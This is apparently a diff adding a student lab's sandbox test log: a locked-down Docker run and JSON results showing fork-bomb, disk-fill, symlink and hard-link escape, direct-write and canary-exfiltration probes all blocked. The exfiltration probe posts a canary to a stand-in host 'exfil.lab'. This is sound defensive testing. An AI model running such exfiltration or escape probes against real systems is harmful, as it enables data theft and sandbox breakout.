@@ -1,0 +1,175 @@
+canary (metadata only): LOGIX_CANARY_aef092bb0d4c7ad5
+image ID: sha256:3983235f151bc659bb79c272c7ccf4bb9a9b0a332c2c3416a3ec85891dce55e5
+argv:
+[
+  "docker.exe",
+  "--context",
+  "desktop-linux",
+  "run",
+  "--rm",
+  "--name",
+  "day24-combined-1bf17663",
+  "--pull",
+  "never",
+  "--network",
+  "none",
+  "--add-host",
+  "exfil.lab:127.0.0.1",
+  "--read-only",
+  "--mount",
+  "type=bind,source=E:\\.tmp\\day24-combined-frftvj89,target=/lab,readonly",
+  "--tmpfs",
+  "/lab/workspace:rw,nosuid,nodev,noexec,size=64m,mode=1777",
+  "--pids-limit",
+  "128",
+  "--memory",
+  "512m",
+  "--memory-swap",
+  "512m",
+  "--cpus",
+  "1",
+  "--cap-drop",
+  "ALL",
+  "--security-opt",
+  "no-new-privileges",
+  "--user",
+  "1000:1000",
+  "--workdir",
+  "/lab",
+  "--env",
+  "D24_OUTSIDE=/lab/outside-link-fixture.txt",
+  "--env",
+  "D24_FILL_PATH=/lab/workspace/d24_fill.bin",
+  "--tmpfs",
+  "/tmp:rw,nosuid,nodev,size=16m,mode=1777",
+  "--security-opt",
+  "seccomp=E:\\Lab_VinUni\\Track2_Day24\\K5-L3L4-Track2-Day24-LeGiaHung-2A202603713-Agent-Sandboxing-Safe-Execution\\submission\\2A202603713\\evidence\\bai-3\\combined\\seccomp-bwrap.json",
+  "sha256:3983235f151bc659bb79c272c7ccf4bb9a9b0a332c2c3416a3ec85891dce55e5",
+  "sh",
+  "-c",
+  "{\nset -eu\nprintf 'D24_MOCK_CONFIG=fixture\n' > workspace/.env\nprintf '%s\n' 'outer Docker limits:'\nfor item in pids.max memory.max memory.swap.max cpu.max; do\n    printf '%s=' \"$item\"\n    cat \"/sys/fs/cgroup/$item\"\ndone\nprintf '%s\n' 'outer workspace limits:'\ndf -k /lab/workspace\ngrep -E '^(CapEff|NoNewPrivs|Seccomp):' /proc/self/status\n} >&2\nstatus=0\ntimeout 45s srt --settings lab/srt-allow.json -- python3 -B check-probe.py fork_bomb disk_fill symlink_traversal hard_link exfiltration direct_write || status=$?\ncat /sys/fs/cgroup/pids.events >&2\nexit \"$status\"\n"
+]
+exit: 0
+stdout:
+{
+  "fork_bomb": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "procs.append(subprocess.Popen([\"sleep\", \"5\"]))",
+        "type": "BlockingIOError",
+        "errno": 11,
+        "name": "EAGAIN",
+        "http_code": null,
+        "message": "[Errno 11] Resource temporarily unavailable"
+      }
+    ]
+  },
+  "disk_fill": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "f.flush()",
+        "type": "OSError",
+        "errno": 28,
+        "name": "ENOSPC",
+        "http_code": null,
+        "message": "[Errno 28] No space left on device"
+      },
+      {
+        "operation": "with open(path, \"wb\") as f:",
+        "type": "OSError",
+        "errno": 28,
+        "name": "ENOSPC",
+        "http_code": null,
+        "message": "[Errno 28] No space left on device"
+      }
+    ]
+  },
+  "symlink_traversal": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "with open(link, \"a\") as f:",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/lab/workspace/evil_symlink'"
+      }
+    ],
+    "fixture_bytes": "day24-link-fixture\n",
+    "devices": [
+      122,
+      155
+    ]
+  },
+  "hard_link": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "make_link(OUTSIDE, link)",
+        "type": "OSError",
+        "errno": 18,
+        "name": "EXDEV",
+        "http_code": null,
+        "message": "[Errno 18] Invalid cross-device link: '/lab/outside-link-fixture.txt' -> '/lab/workspace/evil_hardlink'"
+      }
+    ],
+    "fixture_bytes": "day24-link-fixture\n",
+    "devices": [
+      122,
+      155
+    ]
+  },
+  "exfiltration": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)",
+        "type": "HTTPError",
+        "errno": null,
+        "name": null,
+        "http_code": 403,
+        "message": "HTTP Error 403: Forbidden"
+      }
+    ]
+  },
+  "direct_write": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "return os.open(path, flags | getattr(os, \"O_NOFOLLOW\", 0) | os.O_NONBLOCK)",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/lab/d24-write-fixture.txt'"
+      },
+      {
+        "operation": "with open(path, \"r+b\", opener=open_fixture) as fixture:",
+        "type": "OSError",
+        "errno": 30,
+        "name": "EROFS",
+        "http_code": null,
+        "message": "[Errno 30] Read-only file system: '/lab/d24-write-fixture.txt'"
+      }
+    ],
+    "fixture_bytes": "day24-direct-write:0\n"
+  }
+}
+
+stderr:
+outer Docker limits:
+pids.max=128
+memory.max=536870912
+memory.swap.max=0
+cpu.max=100000 100000
+outer workspace limits:
+Filesystem     1K-blocks  Used Available Use% Mounted on
+tmpfs              65536     4     65532   1% /lab/workspace
+CapEff:	0000000000000000
+NoNewPrivs:	1
+Seccomp:	2
+direct_write: [Errno 30] Read-only file system: '/lab/d24-write-fixture.txt'
+max 2
